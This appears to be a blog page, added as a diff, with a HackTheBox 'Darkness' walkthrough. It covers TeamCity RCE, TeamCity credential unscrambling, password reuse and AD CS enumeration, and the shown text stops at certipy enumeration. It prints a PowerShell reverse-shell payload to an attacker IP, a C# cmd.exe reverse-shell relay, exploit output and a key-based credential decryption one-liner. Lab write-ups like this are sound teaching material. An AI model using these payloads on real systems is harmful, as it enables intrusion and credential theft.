@@ -1,0 +1,732 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta name="color-scheme" content="dark">
+    <meta name="theme-color" content="#0b1114">
+    <meta name="description" content="A full recon-to-root walkthrough of Darkness (HackTheBox, Windows/Easy): TeamCity unauth RCE (CVE-2026-63077), TeamCity VCS credential decryption, password reuse, and AD CS DC impersonation via Certighost (CVE-2026-54121) to DCSync the Administrator hash.">
+    <!-- CSP via meta (GitHub Pages cannot send headers). No inline scripts/styles are used anywhere. -->
+    <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' https://cdn.jsdelivr.net; style-src 'self' 'unsafe-inline' https://cdnjs.cloudflare.com; font-src https://cdnjs.cloudflare.com; img-src 'self' data: https://www.hackthebox.com; connect-src 'none'; object-src 'none'; base-uri 'self'; form-action 'self'">
+    <meta name="google-site-verification" content="5OyKw1aUQ8X818R7vzp-ykhVG2Vx1iujYxZjFb8giOY" />
+    <title>HTB Machine: Darkness — Full Walkthrough - r3yshellz BLOG</title>
+    <link rel="icon" href="data:,">
+    <link rel="stylesheet" href="/css/style.css">
+    <!-- Icon font only (decorative icons are aria-hidden) -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" crossorigin="anonymous" referrerpolicy="no-referrer">
+    <script src="/js/script.js" defer></script>
+</head>
+<body class="writeup-page">
+    <a class="skip-link" href="#main">Skip to content</a>
+
+    <!-- SITE HEADER: sticky bar on mobile, fixed sidebar on desktop -->
+    <header class="site-header">
+        <a class="brand" href="/" aria-label="r3yshellz - go to homepage">
+            <img src="/img/profile.png" alt="" class="profile-pic" width="1024" height="1024" decoding="async">
+            <span class="brand-text">
+                <span class="nickname">r3yshellz</span>
+                <span class="motto">"Hunt Logic, Not Luck"</span>
+            </span>
+        </a>
+
+        <nav class="primary-nav" aria-label="Primary">
+            <a href="/" class="nav-link"><i class="fa-solid fa-house" aria-hidden="true"></i> <span>HOMEPAGE</span></a>
+            <a href="/writeups" class="nav-link" aria-current="page"><i class="fas fa-folder-open" aria-hidden="true"></i> <span>WRITEUPS</span></a>
+            <a href="/profile" class="nav-link"><i class="fas fa-user-shield" aria-hidden="true"></i> <span>PROFILE</span></a>
+        </nav>
+
+        <nav class="social-icons" aria-label="Social links">
+            <a href="https://github.com/reyluchaabiell" target="_blank" rel="noopener noreferrer" aria-label="GitHub (opens in new tab)"><i class="fab fa-github" aria-hidden="true"></i></a>
+            <a href="https://www.linkedin.com/in/reylucha-biel/" target="_blank" rel="noopener noreferrer" aria-label="LinkedIn (opens in new tab)"><i class="fab fa-linkedin" aria-hidden="true"></i></a>
+            <a href="https://www.instagram.com/reylucha_biel/" target="_blank" rel="noopener noreferrer" aria-label="Instagram (opens in new tab)"><i class="fab fa-instagram" aria-hidden="true"></i></a>
+            <a href="mailto:biellreyluchaa@gmail.com" aria-label="Send email"><i class="fas fa-envelope" aria-hidden="true"></i></a>
+        </nav>
+    </header>
+
+    <div class="page">
+        <main id="main" tabindex="-1">
+            <div class="content-inner">
+                <header class="writeup-hero">
+    <div class="hero-main">
+        <div class="hero-meta">
+            <span class="category-badge">BOOT2ROOT</span>
+            <span class="date-text"><i class="fas fa-calendar-alt" aria-hidden="true"></i> <time datetime="2026-12-19">19 Des 2026</time></span>
+        </div>
+        <h1 class="hero-title glitch">HTB Machine: Darkness — Full Walkthrough</h1>
+        
+        <ul class="tag-list" aria-label="Tags">
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> htb</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> boot2root</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> windows</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> active-directory</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> teamcity</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> AD CS</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> DCSync</li>
+            
+        </ul>
+        
+    </div>
+
+    
+    <div class="hero-icon-wrap">
+        <img src="/img/darkness/darkness.webp" alt="" class="writeup-header-icon" width="60" height="60" decoding="async">
+    </div>
+    
+</header>
+
+
+<aside class="tldr-box" aria-labelledby="tldr-title">
+    <h2 id="tldr-title"><i class="fas fa-bolt" aria-hidden="true"></i> TL;DR (Executive Summary)</h2>
+    <p>Unauthenticated RCE on an exposed TeamCity instance leads to a decrypted VCS credential, password reuse into the domain, and an AD CS &#39;Certighost&#39; DC-impersonation bug that ends in DCSync and full domain compromise.</p>
+</aside>
+
+
+<!-- WRAPPER UTAMA: KONTEN DI KIRI, STRIP TOC DI KANAN SESUAI LINGKARAN MERAH -->
+<div class="writeup-layout-wrapper">
+    <main class="writeup-main-column">
+        <article class="writeup-content prose">
+            <table>
+<thead>
+<tr>
+<th>Field</th>
+<th>Detail</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>Author</strong></td>
+<td>r3yshellz</td>
+</tr>
+<tr>
+<td><strong>Platform / Difficulty</strong></td>
+<td>HackTheBox Machine — Easy (585 xp) — Windows</td>
+</tr>
+<tr>
+<td><strong>Machine Author</strong></td>
+<td>TheCyberGeek</td>
+</tr>
+<tr>
+<td><strong>Core Techniques</strong></td>
+<td>Vhost/subdomain enumeration · Unauthenticated RCE (CVE-2026-63077) · TeamCity credential decryption · Password reuse · AD CS abuse / PKINIT (CVE-2026-54121, &quot;Certighost&quot;) · DCSync · Pass-the-Hash</td>
+</tr>
+</tbody>
+</table>
+<h3>Attack Chain Overview</h3>
+<pre><code class="language-mermaid">graph LR
+A[Nmap recon] --&gt; B[AD DS + IIS found]
+B --&gt; C[Subdomain fuzzing]
+C --&gt; D[devops-portal: TeamCity 2026.1.2]
+D --&gt; E[&quot;CVE-2026-63077: unauth RCE&quot;]
+E --&gt; F[Foothold as svc_teamcity]
+F --&gt; G[TeamCity VCS creds: 3DES scramble]
+G --&gt; H[Password reuse -&gt; l.dustiness]
+H --&gt; I[user.txt]
+I --&gt; J[Certipy: Machine template + EDITF flag]
+J --&gt; K[&quot;CVE-2026-54121 Certighost&quot;]
+K --&gt; L[DC01$ certificate -&gt; PKINIT hash]
+L --&gt; M[DCSync Administrator]
+M --&gt; N[Pass-the-Hash]
+N --&gt; O[root.txt]
+</code></pre>
+<h3><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 6h16M4 12h12M4 18h16"/></svg> Simple Explanation</h3>
+<p>Picture a company whose public website looks harmless, but one of its internal tools — a build server — is sitting on the internet with its front door unlocked. Walking through that door gets you a low-level service account, and in that account's paperwork you find a &quot;locked&quot; drawer holding a password that turns out to be secured with a lock anyone can pick. That password happens to work for a real employee login too (password reuse), which gets you further in. From there, a misconfigured &quot;ID card printer&quot; (the certificate authority) can be tricked into issuing an ID badge that claims to belong to the Domain Controller itself — and whoever holds that badge can ask the system for everyone else's passwords. That's the whole story of this box: one exposed tool, one reused password, and one certificate authority that trusted the wrong input.</p>
+<hr>
+<h2>1. Challenge Description</h2>
+<p><strong>Machine Information</strong></p>
+<p>Darkness is an Easy-rated Windows Active Directory machine on HackTheBox. No challenge files or credentials were handed out — this was a black-box assessment starting from nothing but the target IP, typical of a real-world external pentest against a small AD environment.</p>
+<blockquote>
+<p>Note: the target's IP changed between testing sessions due to HackTheBox resetting the instance (<code>10.129.67.151</code> → <code>10.129.9.41</code> / <code>10.129.9.103</code>). All of them refer to the same machine, <code>DC01.DARKNESS.HTB</code>.</p>
+</blockquote>
+<p><strong>Initial access info:</strong></p>
+<table>
+<thead>
+<tr>
+<th>Component</th>
+<th>Detail</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Target</td>
+<td><code>DC01.DARKNESS.HTB</code> (Darkness, HTB — IP reused across sessions as <code>10.129.67.151</code> / <code>10.129.9.41</code> / <code>10.129.9.103</code>)</td>
+</tr>
+<tr>
+<td>Initial Information</td>
+<td>None — pure black-box recon, no credentials or hints provided</td>
+</tr>
+<tr>
+<td>Note</td>
+<td>No challenge files were provided; everything below was discovered through enumeration</td>
+</tr>
+</tbody>
+</table>
+<h2>2. Concepts You Need to Understand</h2>
+<ul>
+<li><strong>Active Directory Domain Services (AD DS):</strong> Microsoft's system for managing users, computers, and permissions across a network from one central &quot;phone book.&quot; Think of it as the HR database and security office of a company, rolled into one — it's why ports like 389 (LDAP) and 88 (Kerberos) show up on almost every Windows domain box.</li>
+<li><strong>Unauthenticated RCE via deserialization (CWE-502):</strong> This happens when a service accepts data from the network and rebuilds it into a live object without checking whether that data is safe. It's like a factory that accepts &quot;build instructions&quot; from strangers and blindly assembles whatever is inside the box — including a bomb.</li>
+<li><strong>TeamCity &quot;scrambled&quot; secrets:</strong> TeamCity (a CI/CD build server) stores passwords used for things like Git access in a &quot;scrambled&quot; format by default — not real encryption, just a reversible 3DES cipher with a fixed, publicly known key unless an administrator sets a custom one. Anyone who can read the config files can read the passwords.</li>
+<li><strong>AD CS &amp; certificate-based impersonation:</strong> Active Directory Certificate Services (AD CS) is Microsoft's internal &quot;ID card office,&quot; issuing certificates that prove who a user or computer is. If the CA can be tricked into trusting unverified data about who's asking, it can hand out an ID badge for someone else — in this case, for the Domain Controller itself.</li>
+<li><strong>DCSync:</strong> A technique that abuses the same replication permissions Domain Controllers use to sync password data with each other. If you can make the domain think you <em>are</em> a Domain Controller, you can ask for anyone's password hash, no exploit required — it's a built-in feature being used exactly as designed, just by the wrong &quot;DC.&quot;</li>
+<li><strong>Pass-the-Hash:</strong> Windows authentication can accept a password's hash directly instead of the plaintext password. If you have the hash, you don't need to crack it — you can log in with it as-is.</li>
+</ul>
+<h2>3. Reconstructing the Thought Process (Recon &amp; Analysis)</h2>
+<p><strong>What I saw first:</strong> A single target IP with no other context.
+<strong>Initial hypothesis:</strong> Given it's an HTB &quot;Boot2Root&quot; box, there's almost certainly a web service and/or Active Directory services to enumerate — standard recon-first approach.
+<strong>Why that made sense:</strong> HTB Windows/AD machines nearly always expose port 80/443 plus the AD DS port cluster (53, 88, 135, 389, 445...), so a full port sweep followed by service/version detection was the obvious first move.</p>
+<h4>Step 1 — Network Reconnaissance</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Map out the target's network footprint.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<pre><code class="language-bash">$ sudo nmap -sS -p- -T4 --min-rate 1000 &lt;TARGET-IP&gt;
+</code></pre>
+<ul>
+<li>Full 1–65535 TCP port sweep, fast scan first to get the complete port list.</li>
+</ul>
+<pre><code class="language-bash">$ sudo ntpdate &lt;TARGET-IP&gt;
+</code></pre>
+<ul>
+<li>Kerberos is strict about clock skew, so syncing local time to the DC up front avoids authentication headaches later when attacking AD services.</li>
+</ul>
+<pre><code class="language-bash">$ nmap -sCV &lt;TARGET-IP&gt;
+</code></pre>
+<ul>
+<li>Default scripts + version detection against the ports found above, to identify exactly what's running.</li>
+</ul>
+<pre><code class="language-bash">echo '&lt;TARGET-IP&gt; darkness.htb dc01.darkness.htb DC01' | sudo tee -a /etc/hosts
+</code></pre>
+<ul>
+<li>Added the domain's hostnames to <code>/etc/hosts</code> so tools that care about SNI/Host headers (and Kerberos, which is picky about names) resolve correctly.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">Nmap scan report for darkness.htb (10.129.9.41)
+Host is up (0.23s latency).
+PORT     STATE SERVICE       VERSION
+53/tcp   open  domain        Simple DNS Plus
+80/tcp   open  http          Microsoft IIS httpd 10.0
+|_http-server-header: Microsoft-IIS/10.0
+|_http-title: Darkness Security
+88/tcp   open  kerberos-sec  Microsoft Windows Kerberos (server time: 2026-12-18 14:10:04Z)
+135/tcp  open  msrpc         Microsoft Windows RPC
+139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn
+389/tcp  open  ldap          Microsoft Windows Active Directory LDAP (Domain: DARKNESS.HTB, Site: Default-First-Site-Name)
+445/tcp  open  microsoft-ds?
+464/tcp  open  kpasswd5?
+593/tcp  open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+636/tcp  open  ssl/ldap      Microsoft Windows Active Directory LDAP (Domain: DARKNESS.HTB)
+3268/tcp open  ldap          Microsoft Windows Active Directory LDAP (Domain: DARKNESS.HTB)
+3269/tcp open  ssl/ldap      Microsoft Windows Active Directory LDAP (Domain: DARKNESS.HTB)
+5985/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+Service Info: Host: DC01; OS: Windows; CPE: cpe:/o:microsoft:windows
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong>
+Full AD DS stack confirmed: Kerberos (88), LDAP (389/3268/636/3269), and a Domain Controller named <code>DC01.DARKNESS.HTB</code>. Alongside that, port 80 is running IIS with a web app (&quot;Darkness Security&quot;) — that's the most promising entry point, so recon turns there next.</p>
+<blockquote>
+<p><strong>Insight:</strong> On AD boxes, always sync your clock with <code>ntpdate</code>/<code>sudo timedatectl</code> before anything Kerberos-related — a skewed clock silently breaks ticket requests and wastes time debugging the wrong problem.</p>
+</blockquote>
+<h4>Step 2 — Website &amp; Subdomain Enumeration</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Find anything hidden behind the public-facing website.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<blockquote>
+<p>Checked the website interface first
+<img src="./assets/gambar.png" alt="Darkness Security homepage">
+<img src="./assets/gambar.png" alt="Darkness Security homepage, footer detail">
+<img src="./assets/gambar.png" alt="Darkness Security homepage, team section"></p>
+</blockquote>
+<ul>
+<li>A static marketing site. Two things stood out: a team member listed as <strong>Lauren Dustiness</strong>, Founder &amp; CEO, and a contact address <code>sales@darkness.htb</code> in the footer. Nothing else looked dynamic, so the next move was directory and subdomain enumeration.</li>
+</ul>
+<pre><code class="language-bash">feroxbuster -u http://darkness.htb/ \
+  -x asp,aspx,ashx,asmx,config,txt,html,zip,bak,old \
+  -w /usr/share/seclists/Discovery/Web-Content/common.txt
+</code></pre>
+<ul>
+<li>Directory + file brute-force with common web extensions.</li>
+</ul>
+<pre><code class="language-bash">$ ffuf -u http://darkness.htb/ \
+  -w /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-5000.txt \
+  -H &quot;Host: FUZZ.darkness.htb&quot; -mc all -ac
+</code></pre>
+<ul>
+<li>Standard subdomain fuzzing against the vhost.</li>
+</ul>
+<blockquote>
+<p><strong>Failed Path:</strong> Directory brute-forcing (<code>common.txt</code>, then the larger <code>raft-medium-words</code>) returned nothing but the static site itself. Subdomain fuzzing with the standard 5,000/20,000/110,000-word lists also came back empty. A detour into enumerating other AD services (Kerberos/LDAP/SMB) directly turned into a dead-end rabbit hole with nothing new. <strong>Lesson:</strong> generic wordlists are tuned for generic targets — once they're exhausted, it's time to <em>think like the organization</em> instead of brute-forcing harder.</p>
+</blockquote>
+<p><strong>The pivot:</strong> the marketing copy described &quot;Darkness&quot; as a security/defense company, which implied internal DevOps tooling (CI/CD, build servers) to manage their own products and the AD CS setup already spotted in the port scan. Modern infrastructure usually means modern DevOps tools too (TeamCity/Jenkins/GitLab, not legacy TFS), and those often sit on hyphenated subdomains (<code>devops-portal</code>, <code>ci-server</code>, etc.) that generic wordlists don't prioritize.</p>
+<pre><code class="language-bash">$ for h in devops-portal devopsportal darkness-devops teamcity-darkness youtrack hub upsource space jetbrains buildserver ci-server; do
+  printf &quot;%-20s &quot; &quot;$h&quot;
+  curl -s -o /dev/null -w &quot;%{http_code} %{size_download}\n&quot; -H &quot;Host: $h.darkness.htb&quot; http://10.129.9.41/
+done
+</code></pre>
+<ul>
+<li>A short, hand-picked list of common DevOps/CI subdomain names, based on that hypothesis.</li>
+</ul>
+<pre><code class="language-bash">$ ffuf -u http://darkness.htb/ \
+  -w /usr/share/wordlists/seclists/Discovery/DNS/n0kovo_subdomains.txt \
+  -H &quot;Host: FUZZ.darkness.htb&quot; -mc all -ac
+</code></pre>
+<ul>
+<li>Confirmed the hypothesis with a wordlist specifically curated for hyphenated/compound subdomain names.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">devops-portal           [Status: 401, Size: 67, Words: 8, Lines: 2, Duration: 2245ms]
+</code></pre>
+<pre><code class="language-bash">echo '&lt;TARGET-IP&gt; devops-portal' | sudo tee -a /etc/hosts
+</code></pre>
+<p><img src="./assets/gambar.png" alt="devops-portal login page"></p>
+<ul>
+<li>The subdomain resolved straight to a <strong>TeamCity</strong> login page — specifically <strong>TeamCity 2026.1.2 (build 222647)</strong>.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong>
+Generic wordlists had been exhausted with nothing to show for it; switching to a hypothesis-driven, organization-specific guess (DevOps/CI naming) uncovered <code>devops-portal</code> — a TeamCity build server. That version immediately looked worth checking against known CVEs.</p>
+<blockquote>
+<p><strong>Insight:</strong> When standard wordlists dry up, read the target's own marketing/about pages for clues about what kind of infrastructure the organization <em>likely</em> runs — then build a small, targeted wordlist around that instead of scaling up to ever-bigger generic ones.</p>
+</blockquote>
+<h2>4. Exploitation Process</h2>
+<h4>Step 3 — Exploiting CVE-2026-63077 (TeamCity Unauthenticated RCE)</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Get a foothold by exploiting the exposed TeamCity instance.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<p>TeamCity 2026.1.2 is affected by <strong>CVE-2026-63077</strong>: a critical (CVSS 9.8) unauthenticated RCE in TeamCity On-Premises, caused by unsafe deserialization (CWE-502) in the build-agent polling protocol, fixed in 2025.11.7 / 2026.1.3. An attacker with HTTP(S) access can bypass authentication entirely and run commands with the privileges of the TeamCity server process.</p>
+<blockquote>
+<p>In short: the build-agent &quot;check-in&quot; endpoint accepts a message pretending to come from a trusted build agent. Because of a flaw in how TeamCity unpacks that message, a malicious payload slips past validation and gets executed on the server.</p>
+</blockquote>
+<pre><code class="language-bash">$ curl -sSI http://devops-portal.darkness.htb/app/agents/v1/
+$ curl -sSI http://devops-portal.darkness.htb/app/agents/v1/ping
+$ curl -sSI http://devops-portal.darkness.htb/app/agents/v1/checkVersion
+</code></pre>
+<ul>
+<li>Confirmed the vulnerable agent-polling endpoints were reachable pre-auth.</li>
+</ul>
+<p>Using the public PoC (<a href="https://github.com/sfewer-r7/CVE-2026-63077">sfewer-r7/CVE-2026-63077</a>) to trigger blind RCE, then chaining to a reverse shell since the PoC doesn't return command output directly:</p>
+<pre><code class="language-bash">$ python3 -c &quot;
+import base64
+payload = '\$client = New-Object System.Net.Sockets.TCPClient(\&quot;10.10.14.89\&quot;,4444); ...'
+print(base64.b64encode(payload.encode('utf-16-le')).decode())
+&quot;
+</code></pre>
+<ul>
+<li>Base64/UTF-16LE-encoded PowerShell reverse shell, built for delivery via <code>-EncodedCommand</code>.</li>
+</ul>
+<pre><code class="language-bash">nc -lvnp 4444
+</code></pre>
+<ul>
+<li>Listener up.</li>
+</ul>
+<p>The first shell that came back was a typical unstable PowerShell reverse shell (no job control, breaks on interactive commands). To stabilize it, I compiled a small C# TCP relay that wraps <code>cmd.exe</code> with its stdin/stdout/stderr redirected across separate threads:</p>
+<pre><code class="language-csharp">using System;
+using System.Diagnostics;
+using System.IO;
+using System.Net.Sockets;
+using System.Threading;
+class S {
+  static TcpClient c; static NetworkStream s; static Process p;
+  static void Main(string[] a) {
+    c = new TcpClient(a[0], int.Parse(a[1]));
+    c.NoDelay = true;
+    s = c.GetStream();
+    var psi = new ProcessStartInfo(&quot;cmd.exe&quot;) {
+      UseShellExecute = false, RedirectStandardInput = true,
+      RedirectStandardOutput = true, RedirectStandardError = true, CreateNoWindow = true
+    };
+    p = Process.Start(psi);
+    new Thread(PumpIn).Start(); new Thread(() =&gt; Pump(p.StandardOutput.BaseStream)).Start();
+    new Thread(() =&gt; Pump(p.StandardError.BaseStream)).Start();
+    p.WaitForExit();
+  }
+  static void PumpIn() {
+    byte[] b = new byte[4096]; int n;
+    while ((n = s.Read(b, 0, b.Length)) &gt; 0) { p.StandardInput.BaseStream.Write(b, 0, n); p.StandardInput.BaseStream.Flush(); }
+  }
+  static void Pump(Stream st) {
+    byte[] b = new byte[4096]; int n;
+    while ((n = st.Read(b, 0, b.Length)) &gt; 0) { s.Write(b, 0, n); s.Flush(); }
+  }
+}
+</code></pre>
+<ul>
+<li>Served it with <code>python3 -m http.server 8000</code>, then used a small PowerShell one-liner (downloaded via the unstable shell) to fetch it, compile it with <code>csc.exe</code>, and launch it — giving a clean, interactive shell.</li>
+</ul>
+<pre><code class="language-bash">python3 gen_shell.py        # builds the download + compile + execute one-liner
+rlwrap nc -lvnp 4444         # catch the stable shell
+bash run.sh                  # trigger it via the exploit
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">$ python3 CVE-2026-63077.py --cmd &quot;powershell -e &lt;base64...&gt;&quot; http://devops-portal.darkness.htb
+=======================================================================================
+Rapid7 Labs - JetBrains TeamCity unauthenticated RCE via agent polling (CVE-2026-63077)
+=======================================================================================
+[+] Targeting: http://devops-portal.darkness.htb
+[+] Registering session: /app/agents/v1/register returned session 1:0172d764aab95784a46ce9ceda38eccd
+[+] Triggering deserialization: /app/agents/v1/commands/error returned HTTP 500
+[+] Triggering JSPWS payload: /b71f0a293436.jspws returned HTTP 200
+[+] Command executed: powershell -e &lt;base64...&gt;
+</code></pre>
+<pre><code class="language-text">$ nc -lvnp 4444
+listening on [any] 4444 ...
+connect to [10.10.14.89] from (UNKNOWN) [10.129.9.41] 57371
+whoami
+darkness\svc_teamcity
+PS C:\TeamCity\bin&gt; hostname
+DC01
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong>
+CVE-2026-63077 confirmed and exploited cleanly with the public PoC, landing a shell as <code>darkness\svc_teamcity</code> — the domain service account running TeamCity itself. The first reverse shell was unstable enough to need the C#-relay upgrade before anything productive could be done with it.</p>
+<h4>Step 4 — Post-Exploitation TeamCity Enumeration</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Find anything in the TeamCity configuration that enables escalation.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<pre><code class="language-bat">:: --- Who are the targets &amp; available lateral paths ---
+whoami /fqdn
+net user l.dustiness /domain
+net group &quot;Domain Admins&quot; /domain
+
+:: --- TeamCity config &amp; VCS roots (credential sources) ---
+dir C:\ProgramData\JetBrains\TeamCity\config
+type C:\ProgramData\JetBrains\TeamCity\config\database.properties
+dir /s /b C:\ProgramData\JetBrains\TeamCity\config\projects
+findstr /S /I &quot;zxx&quot; C:\ProgramData\JetBrains\TeamCity\config\projects\*
+</code></pre>
+<ul>
+<li>TeamCity stores external-system credentials (VCS roots, etc.) inside its project config XML. By default those values are only <em>scrambled</em>, not properly encrypted, and are flagged in the XML with a <code>zxx</code> prefix — unless an admin has configured a custom encryption key (confirmed absent here, since there was no <code>encryption-config.xml</code>).</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">C:\ProgramData\JetBrains\TeamCity\config\projects\PlatformEngineering\vcsRoots\PlatformEngineering_InfraScripts.xml:
+  &lt;param name=&quot;secure:password&quot; value=&quot;&lt;redacted&gt;&quot; /&gt;
+</code></pre>
+<ul>
+<li>A VCS Root credential, scrambled with TeamCity's default fixed-key 3DES-ECB scheme.</li>
+</ul>
+<pre><code class="language-bash">python3 -c 'from Crypto.Cipher import DES3; from binascii import unhexlify
+key=bytes(b &amp; 0xff for b in [61,22,11,57,110,89,-20,-1,0,99,111,-120,55,4,-9,10,11,45,71,-89,21,-99,54,51])
+unscramble = lambda v: (p := DES3.new(key, DES3.MODE_ECB).decrypt(unhexlify(v.lstrip(&quot;zxx&quot;))))[:-p[-1]].decode()
+print(unscramble(&quot;&lt;encrypted value&gt;&quot;))'
+</code></pre>
+<ul>
+<li>TeamCity's default &quot;scrambling&quot; key is publicly documented and reversible, so anyone with read access to the config files — which <code>svc_teamcity</code> has by design — can recover the plaintext password.</li>
+</ul>
+<pre><code class="language-bash">$ nxc winrm 10.129.9.103 -u l.dustiness -p '&lt;REDACTED&gt;'
+</code></pre>
+<pre><code class="language-text">WINRM       10.129.9.103    5985   DC01             [*] Windows 11 / Server 2025 Build 26100 (name:DC01) (domain:DARKNESS.HTB)
+WINRM       10.129.9.103    5985   DC01             [+] DARKNESS.HTB\l.dustiness:&lt;REDACTED&gt; (Pwn3d!)
+</code></pre>
+<ul>
+<li>The decrypted VCS password was reused by the real domain user <code>l.dustiness</code> (the &quot;Lauren Dustiness&quot; spotted on the website earlier) for their WinRM login too.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong>
+Reading TeamCity's own config gave up a &quot;scrambled&quot; (not encrypted) VCS password, and that password turned out to be reused by a real domain account — <code>l.dustiness</code> — for WinRM access. One misconfiguration (default scrambling key) plus one bad habit (password reuse) equals a path straight into the domain.</p>
+<blockquote>
+<p><strong>Caution:</strong> The password recovered in this step has been redacted in this writeup. If you're reproducing this on your own lab, never publish real credentials — even lab ones — verbatim.</p>
+</blockquote>
+<h4>Step 5 — Lateral Movement &amp; AD CS Enumeration</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Find a path from <code>l.dustiness</code> to Administrator.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<pre><code class="language-bash">$ evil-winrm -i 10.129.9.103 -u l.dustiness -p '&lt;REDACTED&gt;'
+</code></pre>
+<pre><code class="language-text">*Evil-WinRM* PS C:\Users\l.dustiness\Desktop&gt; type user.txt
+&lt;redacted&gt;
+</code></pre>
+<ul>
+<li>First flag down. Next step: find a privesc path.</li>
+</ul>
+<pre><code class="language-bash">$ bloodhound-python -u l.dustiness -p '&lt;REDACTED&gt;' -d darkness.htb -dc DC01.darkness.htb -ns 10.129.9.103 -c All
+</code></pre>
+<ul>
+<li>Collected the AD graph to look for ACL-based privesc paths.</li>
+</ul>
+<blockquote>
+<p><strong>Failed Path:</strong> BloodHound showed no outbound ACL edges from <code>l.dustiness</code> toward Administrator or Domain Admins — no classic ACL abuse chain available. <strong>Lesson:</strong> a clean BloodHound graph doesn't mean there's no privesc path; it just means it isn't an <em>ACL</em> path. AD CS deserves its own dedicated look.</p>
+</blockquote>
+<pre><code class="language-bash">$ certipy find -u l.dustiness@darkness.htb -p '&lt;REDACTED&gt;' -dc-ip 10.129.9.103 -vulnerable -enabled -stdout
+</code></pre>
+<ul>
+<li>AD CS surface enumeration: checking for classic ESCx template misconfigurations.</li>
+</ul>
